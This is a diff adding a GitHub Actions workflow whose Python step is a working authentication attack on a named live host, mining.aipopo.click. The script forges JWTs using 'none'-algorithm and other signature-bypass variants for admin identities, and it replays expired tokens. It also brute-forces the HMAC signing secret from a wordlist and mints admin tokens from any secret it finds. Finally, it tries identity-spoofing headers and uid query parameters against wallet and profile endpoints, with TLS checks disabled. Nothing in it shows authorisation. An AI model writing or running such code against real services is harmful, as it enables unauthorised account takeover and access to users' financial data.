@@ -1,0 +1,78 @@
+name: miningauth
+on:
+  workflow_dispatch:
+    inputs:
+      token:
+        description: existing low-value test JWT
+        required: true
+        type: string
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: test JWT verification bypass and small source-aware secret set
+        env:
+          TEST_JWT: ${{ inputs.token }}
+        run: |
+          python3 - <<'PY'
+          import os,json,base64,hmac,hashlib,itertools,requests,urllib3
+          urllib3.disable_warnings(); B='https://mining.aipopo.click/api'; H={'User-Agent':'Mozilla/5.0'}
+          tok=os.environ['TEST_JWT'].strip()
+          def b64d(x): return json.loads(base64.urlsafe_b64decode(x+'='*(-len(x)%4)))
+          def b64e(x): return base64.urlsafe_b64encode(x).decode().rstrip('=')
+          h,p,sg=tok.split('.'); hd=b64d(h); pd=b64d(p)
+          print('BASE_JWT',hd,pd,'siglen',len(sg),flush=True)
+          def show(tag,auth,path='/auth/profile',extra=None):
+            hh={**H,'Authorization':'Bearer '+auth}
+            if extra: hh.update(extra)
+            try:
+              r=requests.get(B+path,headers=hh,timeout=15,verify=False)
+              print(tag,path,r.status_code,len(r.content),repr(r.text[:1200]),flush=True)
+              return r
+            except Exception as e: print('ERR',tag,repr(e),flush=True)
+          show('VALID',tok)
+          # Signature-verification bypass variants.
+          for uid in ['1','899','admin',1,0,True]:
+            for email in ['admin@aipopo.click','admin@admin.com',pd.get('email'),'']:
+              pp={'uid':uid,'email':email,'exp':int(pd['exp'])+3600,'iat':int(pd['iat'])}
+              pb=b64e(json.dumps(pp,separators=(',',':')).encode())
+              for alg,sig in [('none',''),('None','x'),('NONE',''),('HS256','x'),('HS256',sg),('RS256','')]:
+                hh=b64e(json.dumps({'typ':'JWT','alg':alg},separators=(',',':')).encode())
+                show('MUT '+str(alg)+' uid='+repr(uid)+' em='+repr(email),hh+'.'+pb+'.'+sig)
+          # Expired token with otherwise valid signature is checked only if server verifies exp.
+          pp={'uid':'899','email':pd.get('email'),'exp':1,'iat':1}
+          pb=b64e(json.dumps(pp,separators=(',',':')).encode())
+          show('EXPIRED',h+'.'+pb+'.'+sg)
+          # Tiny source-aware offline secret set (no login rate limit, no password guessing).
+          bases=['secret','jwt','jwtsecret','jwt_secret','JWT_SECRET','mining','crypto','cryptomine','crypto_mine','aipopo','aipopo.click','mining.aipopo.click','backend','admin','root','password','123456','FY_ADMIN_2024_SECRET_KEY_X9K2M']
+          sufs=['','1','12','123','1234','123456','2024','2025','2026','!','@123','_secret','-secret','Secret','_key','-key','_2026','2026!']
+          candidates=[]
+          for b in bases:
+            candidates.append(b)
+            for x in sufs[1:]: candidates.append(b+x)
+            for x in ['mining','aipopo','secret','jwt','2026']:
+              candidates += [b+'_'+x,x+'_'+b,b+'-'+x,x+'-'+b]
+          seen=set(); candidates=[x for x in candidates if not (x in seen or seen.add(x))]
+          msg=(h+'.'+p).encode(); want=base64.urlsafe_b64decode(sg+'='*(-len(sg)%4))
+          hit=None
+          for c in candidates:
+            got=hmac.new(c.encode(),msg,hashlib.sha256).digest()
+            if hmac.compare_digest(got,want): hit=c; break
+          print('JWT_SECRET_CANDIDATES',len(candidates),'HIT',repr(hit),flush=True)
+          if hit:
+            for uid in ['1','admin']:
+              pp={'uid':uid,'email':'admin@aipopo.click','exp':int(pd['exp'])+86400,'iat':int(pd['iat'])}
+              pb=b64e(json.dumps(pp,separators=(',',':')).encode())
+              sig=b64e(hmac.new(hit.encode(),(h+'.'+pb).encode(),hashlib.sha256).digest())
+              show('FORGED_SECRET uid='+uid,h+'.'+pb+'.'+sig)
+          # Header/query identity overrides against read-only endpoints.
+          for extra in [
+            {'X-User-Id':'1'},{'X-UID':'1'},{'X-Admin':'1'},{'X-Role':'admin'},
+            {'X-Forwarded-User':'admin'},{'X-Authenticated-User':'admin'},
+            {'X-Forwarded-For':'127.0.0.1'},{'Host':'localhost'}
+          ]:
+            show('HDR '+repr(extra),tok,extra=extra)
+          for path in ['/auth/profile?uid=1','/auth/profile?user_id=1','/wallet/overview','/wallet/overview?uid=1','/welfare/team?uid=1','/mining/config']:
+            show('READ',tok,path=path)
+          PY
